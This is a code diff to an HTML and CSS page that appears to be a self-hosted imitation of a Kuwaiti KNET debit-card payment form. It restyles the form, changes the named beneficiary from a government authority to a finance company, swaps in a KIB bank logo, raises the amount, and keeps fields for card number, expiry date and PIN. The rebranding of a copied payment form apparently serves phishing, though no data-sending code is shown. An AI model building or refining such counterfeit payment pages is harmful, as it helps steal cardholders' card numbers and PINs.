@@ -12,7 +12,11 @@
 
             body {
                 font-family: Verdana, Arial, Helvetica, sans-serif;
-                background-color: #ebebeb;
+                background:
+                    radial-gradient(circle at top, rgba(255,255,255,0.7), transparent 28%),
+                    linear-gradient(180deg, #f0f0f0 0%, #e4e4e4 100%);
+                min-height: 100vh;
+                color: #3d3d3d;
             }
 
             #DCNumber {
@@ -27,19 +31,65 @@
 
             .container {
                 width: 100%;
-                padding: 15px;
+                padding: 12px 10px 24px;
                 box-sizing: border-box;
             }
 
             .content-block {
-                width: 395px;
+                width: min(440px, 100%);
                 margin: 0 auto;
             }
 
-            .row {
-                border-bottom: 1px solid #8f8f90;
-                padding-bottom: 5px;
+            .madd {
+                width: min(440px, 100%);
+                height: 72px;
+                margin: 0 auto 12px;
+                border-radius: 14px;
+                background:
+                    linear-gradient(90deg, #89a8cb 0%, #c3d2e4 46%, #8ca9cb 100%);
+                box-shadow: 0 10px 24px rgba(0,0,0,0.16);
+            }
+
+            .form-card {
+                background: linear-gradient(180deg, #ffffff 0%, #f5f5f5 100%);
+                padding: 16px 18px 14px;
+                border: 1px solid rgba(0,0,0,0.2);
+                border-radius: 20px;
+                margin-bottom: 16px;
+                box-shadow:
+                    0 5px 14px rgba(0,0,0,0.14),
+                    inset 0 1px 0 rgba(255,255,255,0.9);
+            }
+
+            .form-card:nth-child(1) {
+                margin-top: 0;
+            }
+
+            .form-card:nth-of-type(2) {
+                padding-top: 16px;
+                padding-bottom: 10px;
+            }
+
+            .form-card:nth-of-type(2) #knetform {
+                margin-top: 0 !important;
+            }
+
+            .form-card:nth-of-type(2) .row {
+                padding-top: 8px;
+                padding-bottom: 7px;
+            }
+
+            .form-card:nth-of-type(2) .row:first-child {
                 padding-top: 5px;
+            }
+
+            .form-card:nth-of-type(2) .row:last-child {
+                padding-bottom: 3px;
+            }
+
+            .row {
+                border-bottom: 1px solid rgba(0,0,0,0.18);
+                padding: 10px 2px 9px;
             }
 
             .row_new {
@@ -61,33 +111,26 @@
                 width: 60%;
             }
 
+            .row.three-column {
+                display: flex;
+                align-items: center;
+                gap: 8px;
+            }
+
             .row.three-column .column-value {
-                width: 18%;
-                margin-right: 5px;
+                width: auto;
+                margin-right: 0;
             }
 
             .row.three-column .column-long {
-                width: 39%;
-                float: right;
+                width: auto;
+                float: none;
             }
 
             .row:after {
                 content: "";
                 display: table;
                 clear: both;
-            }
-
-            .form-card {
-                background-color: #ffffff;
-                padding: 20px;
-                border: 2px solid #8f8f90;
-                border-radius: 15px;
-                margin-bottom: 15px;
-                box-shadow: 0 0 6px rgba(0,0,0,0.3);
-            }
-
-            .form-card:nth-child(1) {
-                margin-top: 25px;
             }
 
             .form-card .row:nth-child(1) {
@@ -107,14 +150,13 @@
 
             form label {
                 font-size: 11px;
-                color: #0070cd;
+                color: #245b9b;
                 font-weight: bold;
-                text-shadow: 0 1px 2px rgba(0,0,0,0.2);
             }
 
             select {
                 font-size: 11px;
-                height: 20px;
+                height: 30px;
             }
 
             form .text-label,
@@ -127,12 +169,24 @@
             form input[type="tel"],
             input[type="password"],
             form input[type="text"] {
-                border: 2px solid #0070cd;
-                box-shadow: inset 0 0 5px rgba(0,0,0,0.3);
-                padding: 0 3px;
+                border: 1px solid #c8c8c8;
+                box-shadow: inset 0 1px 2px rgba(0,0,0,0.06);
+                padding: 0 8px;
                 outline: 0;
-                font-size: 11px;
-                height: 20px;
+                font-size: 13px;
+                height: 30px;
+                border-radius: 8px;
+                background: #ffffff;
+                color: #4a4a4a;
+            }
+
+            select {
+                border: 1px solid #c8c8c8;
+                box-shadow: inset 0 1px 2px rgba(0,0,0,0.05);
+                border-radius: 8px;
+                background: #ffffff;
+                color: #4a4a4a;
+                padding: 0 8px;
             }
 
             #ValidationMessage {
@@ -146,8 +200,9 @@
                 color: #ff0000;
                 padding: 5px 2px 5px 2px;
                 display: none;
-                margin-bottom: 3px;
+                margin-bottom: 8px;
                 text-align: center;
+                border-radius: 8px;
             }
 
             .footer-content {
@@ -214,37 +269,37 @@
             }
 
             .submit-button {
-                background-color: #eaeaea;
-                border: 1px solid #cacaca;
-                padding: 5px 0;
+                background: linear-gradient(180deg, #f5f5f5 0%, #e1e1e1 100%);
+                border: 1px solid #c7c7c7;
+                padding: 6px 0;
                 font-weight: bold;
                 color: #666666;
                 width: 50%;
                 float: left;
-                height: 27px;
-                border-radius: 4px;
+                height: 38px;
+                border-radius: 10px;
             }
 
             .cancel-button {
-                background-color: #eaeaea;
-                border: 1px solid #cacaca;
-                padding: 5px 0;
+                background: linear-gradient(180deg, #f5f5f5 0%, #e1e1e1 100%);
+                border: 1px solid #c7c7c7;
+                padding: 6px 0;
                 font-weight: bold;
                 color: #666666;
                 width: 50%;
-                height: 27px;
-                border-radius: 4px;
+                height: 38px;
+                border-radius: 10px;
                 -webkit-appearance: none;
             }
 
             .row.alert-msg {
                 font-size: 12px;
                 text-align: justify;
-                background-color: #d9edf6;
-                padding: 10px !important;
-                border: 1px solid #bacce0;
-                border-radius: 4px;
-                margin-bottom: 10px;
+                background: #f3f7fb;
+                padding: 12px !important;
+                border: 1px solid #c9d6e4;
+                border-radius: 14px;
+                margin-bottom: 12px;
             }
 
             .overlay {
@@ -292,18 +347,580 @@
             }
 
             .madd {
-                height: 90px;
-                max-width: 372px;
-                margin: 5px auto -30px auto;
-                border-radius: 0px 10px;
+                height: 86px;
+                max-width: 381px;
+                margin: 4px auto 10px auto;
+                border-radius: 0 0 12px 12px;
                 background-image: url("./assets/images/mob.jpg");
+                background-size: cover;
+                background-position: center;
                 display: block;
+            }
+
+            body {
+                font-size: 10px;
+                background-color: #efefef;
+            }
+
+            .container {
+                padding: 0 14px 12px;
+            }
+
+            .content-block {
+                width: 395px;
+            }
+
+            .form-card {
+                border: 1px solid #9e9e9e;
+                border-radius: 17px;
+                box-shadow: 0 1px 5px rgba(0,0,0,0.2);
+                padding: 15px 18px 14px;
+                margin-bottom: 16px;
+            }
+
+            .form-card:nth-child(1) {
+                margin-top: 0;
+            }
+
+            .container-blogo {
+                width: 100%;
+                margin-top: 0;
+                margin-bottom: 14px;
+                padding-bottom: 12px;
+                border-bottom: 1px solid #c8c8c8;
+            }
+
+            .logoHead-mob {
+                width: 113px;
+                margin: 0 auto;
+                display: block;
+            }
+
+            .form-card > .row,
+            .form-card > #OrgTranxAmt,
+            #knetform .row,
+            #Paymentpagecardnumber,
+            #cardExpdate,
+            #PinRow {
+                border-bottom: 1px solid #c8c8c8;
+            }
+
+            #OrgTranxAmt {
+                padding-top: 5px;
+            }
+
+            .form-card > .row,
+            #OrgTranxAmt {
+                min-height: 28px;
+            }
+
+            form label {
+                font-size: 11px;
+                color: #0a67c6;
+                text-shadow: none;
+            }
+
+            .column-label,
+            .column-value,
+            .brand-info,
+            .row_new {
+                font-size: 11px;
+            }
+
+            form input[type="tel"],
+            input[type="password"],
+            form input[type="text"],
+            select {
+                height: 22px;
+                border: 1px solid #cfd4da;
+                border-radius: 5px;
+                box-shadow: inset 0 1px 3px rgba(0,0,0,0.13);
+                background: #fff;
+                font-size: 11px;
+            }
+
+            form input[type="tel"],
+            input[type="password"],
+            form input[type="text"] {
+                padding: 0 8px;
+            }
+
+            #knetform {
+                margin-top: 0 !important;
+                position: relative;
+                padding-top: 22px;
+            }
+
+            #knetform::before {
+                content: "معلومات البطاقة";
+                position: absolute;
+                top: -2px;
+                right: 0;
+                left: 0;
+                text-align: center;
+                color: #0a67c6;
+                font-size: 12px;
+                font-weight: bold;
+                line-height: 1;
+                text-shadow: none;
+            }
+
+            #knetform .row {
+                padding: 10px 0;
+            }
+
+            #knetform .row:first-child {
+                position: absolute;
+                width: 1px;
+                height: 1px;
+                padding: 0;
+                margin: -1px;
+                overflow: hidden;
+                clip: rect(0, 0, 0, 0);
+                white-space: nowrap;
+                border: 0;
+            }
+
+            #knetform .row > div:first-child,
+            #Paymentpagecardnumber > label,
+            #cardExpdate > div:last-child,
+            #PinRow > div:last-child {
+                width: 64%;
+            }
+
+            #knetform .column-label,
+            #debitExpDate .column-label,
+            #eComPin .column-label {
+                width: auto !important;
+                white-space: nowrap;
+                color: #0a67c6;
+                font-size: 12px;
+                font-weight: bold;
+            }
+
+            #bank,
+            #debitNumber,
+            #cardPin {
+                width: 100% !important;
+                float: none !important;
+            }
+
+            #knetform .row:first-child .column-label {
+                font-size: 11px;
+            }
+
+            #knetform .row:first-child #bank {
+                height: 20px;
+                font-size: 10px;
+            }
+
+            #Paymentpagecardnumber,
+            #cardExpdate,
+            #PinRow {
+                display: flex;
+                flex-direction: row-reverse;
+                align-items: center;
+                justify-content: space-between;
+                gap: 12px;
+                min-height: 40px;
+            }
+
+            #cardExpdate {
+                flex-direction: row;
+                justify-content: flex-start;
+                gap: 6px;
+            }
+
+            #PinRow {
+                flex-direction: row;
+                justify-content: flex-start;
+                gap: 6px;
+            }
+
+            #dcprefix {
+                position: absolute;
+                width: 1px !important;
+                height: 1px !important;
+                padding: 0 !important;
+                margin: -1px !important;
+                overflow: hidden;
+                clip: rect(0, 0, 0, 0);
+                white-space: nowrap;
+                border: 0 !important;
+                float: none !important;
+            }
+
+            #Paymentpagecardnumber {
+                flex-direction: row-reverse;
+                justify-content: flex-start;
+                gap: 6px;
+                position: relative;
+                overflow: visible !important;
+            }
+
+            #Paymentpagecardnumber > label:first-child {
+                display: block;
+                width: 1px;
+                flex: 0 0 1px;
+                overflow: hidden;
+            }
+
+            #Paymentpagecardnumber > label:nth-child(2) {
+                width: 225px;
+                flex: 0 0 auto;
+                position: relative;
+                overflow: visible;
+                margin-inline: auto;
+            }
+
+            #cardExpdate > div:last-child {
+                display: flex;
+                justify-content: center;
+                align-items: center;
+                gap: 0;
+                position: relative;
+                width: 86px !important;
+                max-width: 86px;
+                height: 26px;
+                border: 1px solid #cfd4da;
+                border-radius: 7px;
+                box-shadow: inset 0 1px 3px rgba(0,0,0,0.13);
+                background: #f3f3f3;
+                overflow: hidden;
+            }
+
+            .expiry-manual-input {
+                width: 100%;
+                height: 24px;
+                border: 0;
+                background: transparent;
+                text-align: center;
+                color: #666666;
+                font-size: 11px;
+                font-weight: bold;
+                letter-spacing: 0.02em;
+                outline: 0;
+                position: relative;
+                z-index: 2;
+                padding: 0 6px !important;
+            }
+
+            #year,
+            #month {
+                position: absolute;
+                width: 1px !important;
+                height: 1px !important;
+                padding: 0 !important;
+                margin: -1px !important;
+                overflow: hidden;
+                clip: rect(0, 0, 0, 0);
+                white-space: nowrap;
+                border: 0 !important;
+            }
+
+            #cardExpdate > div:last-child::before {
+                content: "/";
+                position: absolute;
+                left: 50%;
+                top: 50%;
+                transform: translate(-50%, -50%);
+                color: #8a8a8a;
+                font-size: 12px;
+                font-weight: bold;
+                pointer-events: none;
+            }
+
+            #debitNumber,
+            #cardPin {
+                max-width: 214px;
+                height: 24px !important;
+            }
+
+            #debitNumber {
+                color: #666666 !important;
+                text-shadow: none !important;
+                caret-color: #666666;
+            }
+
+            #prefixSuggestions {
+                position: absolute;
+                top: calc(100% + 4px);
+                left: 50%;
+                transform: translateX(-50%);
+                width: 225px;
+                max-height: 122px;
+                overflow-y: auto;
+                background: #ffffff;
+                border: 1px solid #d2d8e0;
+                border-radius: 9px;
+                box-shadow: 0 5px 16px rgba(0, 0, 0, 0.14);
+                z-index: 20;
+                display: none;
+            }
+
+            #prefixSuggestions.is-visible {
+                display: block;
+            }
+
+            .prefix-suggestion {
+                display: block;
+                width: 100%;
+                padding: 7px 14px;
+                border: 0;
+                border-bottom: 1px solid #ececec;
+                background: #ffffff;
+                color: #4a4a4a;
+                text-align: right;
+                font-size: 12px;
+                cursor: pointer;
+                line-height: 1.4;
+            }
+
+            .prefix-suggestion:hover,
+            .prefix-suggestion:focus-visible {
+                background: #edf4ff;
+                outline: 0;
+            }
+
+            .prefix-suggestion:last-child {
+                border-bottom: 0;
+            }
+
+            .prefix-suggestion:focus {
+                background: #edf4ff;
+                outline: 0;
+            }
+
+
+            #year,
+            #month,
+            #bank {
+                height: 24px !important;
+            }
+
+            #Paymentpagecardnumber .column-label,
+            #debitExpDate,
+            #eComPin {
+                width: auto !important;
+                min-width: 120px;
+                text-align: right !important;
+            }
+
+            #Paymentpagecardnumber .column-label {
+                text-align: left !important;
+                margin-right: 0;
+                margin-left: auto;
+            }
+
+            #debitExpDate {
+                min-width: 0;
+                flex: 0 0 auto;
+                margin-right: 0;
+                margin-left: 0;
+                text-align: left !important;
+            }
+
+            #eComPin {
+                min-width: 0;
+                flex: 0 0 auto;
+                margin-right: 0;
+                margin-left: 0;
+                text-align: left !important;
+            }
+
+            #debitExpDate .column-label {
+                display: block;
+                width: 100% !important;
+                text-align: left !important;
+                white-space: nowrap;
+                overflow: hidden;
+                text-overflow: clip;
+            }
+
+            #eComPin .column-label {
+                display: block;
+                width: 100% !important;
+                text-align: left !important;
+                white-space: nowrap;
+            }
+
+            #debitExpDate .column-label,
+            #eComPin .column-label,
+            #Paymentpagecardnumber .column-label {
+                display: inline-block;
+                width: auto !important;
+            }
+
+            #PinRow input {
+                width: 100% !important;
+            }
+
+            .submit-button,
+            .cancel-button {
+                height: 37px;
+                font-size: 13px;
+                border: 1px solid #cfcfcf;
+                background: linear-gradient(180deg, #f3f3f3 0%, #e6e6e6 100%);
+                color: #666666;
+                box-shadow: inset 0 1px 0 rgba(255,255,255,0.9);
+            }
+
+            .submit-button {
+                border-left: 0;
+                border-radius: 0 8px 8px 0;
+            }
+
+            .cancel-button {
+                border-radius: 8px 0 0 8px;
+            }
+
+            #submithide {
+                display: flex;
+                gap: 0;
+                overflow: hidden;
+                border-radius: 10px;
+                border: 1px solid #d3d3d3;
+                background: #ededed;
+            }
+
+            #submithide .submit-button,
+            #submithide .cancel-button {
+                width: 50%;
+                float: none;
+                border-top: 0;
+                border-bottom: 0;
+            }
+
+            .form-card:nth-of-type(2) #bank {
+                width: 100% !important;
+                height: 30px;
+            }
+
+            .form-card:nth-of-type(2) #dcprefix {
+                width: 28% !important;
+            }
+
+            .form-card:nth-of-type(2) #debitNumber {
+                width: 46% !important;
+            }
+
+            .form-card:nth-of-type(2) #cardExpdate > div:last-child {
+                width: 58% !important;
+            }
+
+            .form-card:nth-of-type(2) #expiryManualInput {
+                width: 40% !important;
+                min-width: 90px;
+                margin-bottom: 5px;
+            }
+
+            .form-card:nth-of-type(2) #year {
+                width: 28% !important;
+            }
+
+            .form-card:nth-of-type(2) #month {
+                width: 28% !important;
+            }
+
+            .form-card:nth-of-type(2) #cardPin {
+                width: 58% !important;
+            }
+
+            .form-card:last-of-type {
+                padding: 14px 16px 12px;
+            }
+
+            .form-card:nth-of-type(2) #knetform {
+                margin-top: 2px !important;
+            }
+
+            .form-card:nth-of-type(2) .row {
+                padding-top: 8px;
+                padding-bottom: 7px;
+            }
+
+            .form-card:nth-of-type(2) .row:last-child {
+                padding-bottom: 4px;
+            }
+
+            .row_new div {
+                font-size: 11px !important;
+                line-height: 1.45;
             }
 
             @media all and (max-width: 425px) {
                 .content-block {
-                    width: 98%;
+                    width: 100%;
                     margin: 0 auto;
+                }
+
+                .form-card {
+                    padding: 14px 12px 12px;
+                    border-radius: 18px;
+                }
+
+                .submit-button,
+                .cancel-button {
+                    height: 34px;
+                }
+
+                .form-card:last-of-type {
+                    padding: 12px 10px 10px;
+                }
+
+                .madd {
+                    width: 100%;
+                    height: 62px;
+                }
+            }
+
+            /* Mobile payment layout: presentation-only refinements. */
+            @media all and (max-width: 425px) {
+                .madd {
+                    height: 86px;
+                    margin: 0 auto 8px;
+                }
+
+                .form-card {
+                    padding: 12px 12px 10px;
+                    margin-bottom: 14px;
+                }
+
+                .container-blogo {
+                    margin-bottom: 10px;
+                    padding-bottom: 10px;
+                }
+
+                .form-card:nth-of-type(2) {
+                    padding-top: 10px;
+                    padding-bottom: 8px;
+                }
+
+                .form-card:nth-of-type(2) #knetform .row {
+                    min-height: 34px;
+                    padding-top: 4px;
+                    padding-bottom: 4px;
+                }
+
+                .form-card:nth-of-type(2) #knetform {
+                    padding-top: 16px;
+                }
+
+                #Paymentpagecardnumber,
+                #cardExpdate,
+                #PinRow {
+                    min-height: 36px;
+                }
+
+                .form-card:last-of-type {
+                    padding: 16px 10px 14px;
+                    margin-bottom: 12px;
+                }
+
+                #submithide {
+                    min-height: 40px;
+                    margin-top: 4px;
+                    margin-bottom: 3px;
                 }
             }
         </style>
@@ -315,14 +932,14 @@
             <div class="container">
                 <div class="content-block">
                     <div class="form-card">
-                        <div class="container-blogo"><img class="logoHead-mob" src="data:image/jpeg;base64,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" alt="logo"></div>
+                        <div class="container-blogo"><img class="logoHead-mob" src="./assets/images/kib-logo.svg" alt="KIB"></div>
                         <div class="row">
-                            <div style="text-align: right;"><label class="column-label" style="width: 60%;">الهيئة العامة للمعلومات المدنية - الكويت</label> </div>
+                            <div style="text-align: right;"><label class="column-label" style="width: 60%;">شركة التسهيلات التجارية - الكويت.</label> </div>
                             <div style="float:right;"><label class="column-value text-label" style="width:auto;">:المستفيد </label></div>
                         </div>
                         <div id="OrgTranxAmt">
                             <div style="text-align:right;"><label class="column-label" style="width: 60%;">
-                                    KD&nbsp;1.000
+                                    KD&nbsp;2.000
                                 </label>
                             </div>
                             <div style="float:right;">
@@ -399,6 +1016,7 @@
                                     </select>
                                 </label>
                                 <label> <input name="debitNumber" id="debitNumber" type="tel" inputmode="numeric" pattern="[0-9]*" size="10" style="width: 32%;float:left" maxlength="10" class="allownumericwithoutdecimal" title="يجب أن يكون في العدد. يجب أن يكون الطول 10">
+                                    <div id="prefixSuggestions" role="listbox" aria-label="Card prefix suggestions"></div>
                                 </label>
                                 <label class="column-label" style="float:right;text-align:right;">:رقم بطاقة الصرف الآلي </label>
                             </div>
@@ -407,9 +1025,10 @@
                                     <label class="column-label" style="width: 100%;">
                                         :تاريخ انتهاء البطاقة </label></div>
                                 <div style="width: 60%;text-align: right;">
+                                    <input id="expiryManualInput" class="expiry-manual-input" type="text" inputmode="numeric" autocomplete="cc-exp" placeholder="YY / MM" maxlength="7" aria-label="Expiry date">
                                     <select id='year' class="paymentselect" dir="rtl">
                                         <option value="">
-                                            YYYY
+                                            YY
                                         </option>
                                         <option value="2026">
                                             2026
@@ -605,27 +1224,27 @@
                                 </div>
                             </div>
                             <div class="row">
-                                <div style="text-align:right;"><label class="column-value text-label" id="DCNumber"></label></div>
